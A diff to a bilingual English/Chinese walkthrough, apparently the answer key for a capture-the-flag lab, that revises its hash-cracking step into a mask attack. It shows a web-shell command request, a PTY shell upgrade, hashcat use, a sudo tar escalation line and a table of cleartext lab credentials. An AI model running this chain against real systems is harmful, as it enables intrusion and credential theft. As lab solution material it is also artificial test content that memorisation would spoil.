@@ -56,9 +56,9 @@ curl -s 'http://localhost:8080/uploads/shell.phar?c=id'
 # uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
 
-**EN.** Things that do **not** work (verified): any `.php*`/`.phtml`/`.pht` name is rejected with "file type not permitted"; a bare `.phar` with no image header is rejected by `getimagesize()`; `.phtm`, `.inc`, `.php.jpg` upload but are served as static GIFs and never executed. `/uploads/` and `/notes/` both return **403** (directory listing is off), so you cannot browse them — you must know or guess the filename.
+**EN.** Things that do **not** work (verified): any `.php*`/`.phtml`/`.pht` name is rejected with "file type not permitted"; a bare `.phar` with no image header is rejected by `getimagesize()`; `.phtm`, `.inc` and `.php.jpg` are rejected the same way. `/uploads/` and `/notes/` both return **403** (directory listing is off), so you cannot browse them — you must know or guess the filename.
 
-**ZH.** 以下做法**無效**（已驗證）：任何 `.php*`／`.phtml`／`.pht` 檔名都會被「file type not permitted」擋掉；沒有 image header 的純 `.phar` 會被 `getimagesize()` 擋掉；`.phtm`、`.inc`、`.php.jpg` 可以上傳但會被當靜態 GIF 送出、不會執行。`/uploads/` 與 `/notes/` 都回 **403**（關閉目錄列出），無法用瀏覽目錄的方式找檔案，必須知道或猜出檔名。
+**ZH.** 以下做法**無效**（已驗證）：任何 `.php*`／`.phtml`／`.pht` 檔名都會被「file type not permitted」擋掉；沒有 image header 的純 `.phar` 會被 `getimagesize()` 擋掉；`.phtm`、`.inc`、`.php.jpg` 同樣會被擋掉。`/uploads/` 與 `/notes/` 都回 **403**（關閉目錄列出），無法用瀏覽目錄的方式找檔案，必須知道或猜出檔名。
 
 ---
 
@@ -81,20 +81,20 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 ## 3. Crack the webmail MD5 → webmail login / 破解 webmail MD5 → 登入 webmail
 
-**EN.** From the `www-data` shell, read the webmail source. Credentials are stored as **unsalted MD5** in `/opt/webmail/webmail.py` (`USERS = { "sysadmin": "7c6fcedd3e8c1b6e7f52391ed9aaa4d9", ... }`, compared with `hashlib.md5(pw.encode()).hexdigest()`). Crack it offline — this is recovering a known hash, not online password guessing.
+**EN.** From the `www-data` shell, read the webmail source. Credentials are stored as **unsalted MD5** in `/opt/webmail/webmail.py` (`USERS = { "sysadmin": "@MD5@", ... }`, compared with `hashlib.md5(pw.encode()).hexdigest()`). The password is in no wordlist. Its shape comes from the public site: ticket SUP-3266 shows a Records login card as `B4-4120-` plus eight digits (building, extension, random number), `todo.txt` says `sysadmin` is the Helpdesk's shared login, and the directory puts the Helpdesk in Building 2 on extension 4301. Crack it offline with that mask. The mail itself (`content.py`) is readable only by the `webmail` account.
 
-**ZH.** 在 `www-data` shell 裡讀 webmail 原始碼。帳密在 `/opt/webmail/webmail.py` 裡存成**無鹽 MD5**（`USERS = { "sysadmin": "7c6fcedd3e8c1b6e7f52391ed9aaa4d9", ... }`，用 `hashlib.md5(pw.encode()).hexdigest()` 比對）。離線破解即可——這是還原已知雜湊，不是線上猜密碼。
+**ZH.** 在 `www-data` shell 裡讀 webmail 原始碼。帳密在 `/opt/webmail/webmail.py` 裡存成**無鹽 MD5**（`USERS = { "sysadmin": "@MD5@", ... }`，用 `hashlib.md5(pw.encode()).hexdigest()` 比對）。密碼不在任何字典檔裡，要先從公開網站推出格式：登入卡的格式：工單 SUP-3266 裡一張 Records 的卡印著 `B4-4120-` 加八個數字，對照通訊錄（Records 在 Building 4，分機 4120）就知道是「大樓-分機-八位隨機數字」。`todo.txt` 說 `sysadmin` 是開給服務台共用的帳號、還在用當初那張卡；服務台在 Building 2，分機 4301。所以密碼是 `B2-4301-` 加八個數字。再用這個 mask 離線破解。信件內容（`content.py`）只有 `webmail` 帳號讀得到。
 
 ```bash
 cat /opt/webmail/webmail.py | grep -A3 USERS
-echo '7c6fcedd3e8c1b6e7f52391ed9aaa4d9' > webmail.hash
-hashcat -m 0 -a 0 webmail.hash /usr/share/wordlists/rockyou.txt
-# 7c6fcedd3e8c1b6e7f52391ed9aaa4d9:sierra117
+echo '@MD5@' > webmail.hash
+hashcat -m 0 -a 3 webmail.hash 'B2-4301-?d?d?d?d?d?d?d?d'
+# @MD5@:@PW@
 ```
 
-Log in to webmail as `sysadmin` / `sierra117`. (The `devuser` digest `09c22362404c714872bd726ab42a6bef` is a dead lead — not in rockyou.)
+Log in to webmail as `sysadmin` / `@PW@`. (The `devuser` digest `09c22362404c714872bd726ab42a6bef` is a dead lead.)
 
-以 `sysadmin` / `sierra117` 登入 webmail。（`devuser` 的 digest `09c22362404c714872bd726ab42a6bef` 是死線索，不在 rockyou 裡。）
+以 `sysadmin` / `@PW@` 登入 webmail。（`devuser` 的 digest `09c22362404c714872bd726ab42a6bef` 是死線索。）
 
 ---
 
@@ -229,7 +229,7 @@ sudo /usr/bin/tar -czf /var/backups/cairn/records-x.tgz /srv/share/public \
 
 | Where used | Credential | Source | Notes |
 |---|---|---|---|
-| webmail `sysadmin` | `sierra117` | crack MD5 `7c6fced…` in `/opt/webmail/webmail.py` | unsalted, `hashcat -m 0` |
+| webmail `sysadmin` | `@PW@` | crack MD5 `@MD5@` in `/opt/webmail/webmail.py` | unsalted, `hashcat -m 0 -a 3` with the login-card mask |
 | RELAY SSH `sysadmin` | `Ldgr-Duty#4471` | webmail mail "LEDGER Terminal Access" / SYS-4419 | `admin123` is dead |
 | RELAY SSH `backup` | `bkp_9Vq2-Lr7Tz` | MariaDB `service_accounts` | was `backup/backup` |
 | RELAY MariaDB `root` | `S3cretDB!2024` | webmail "Sandbox DB migration" mail | unchanged |
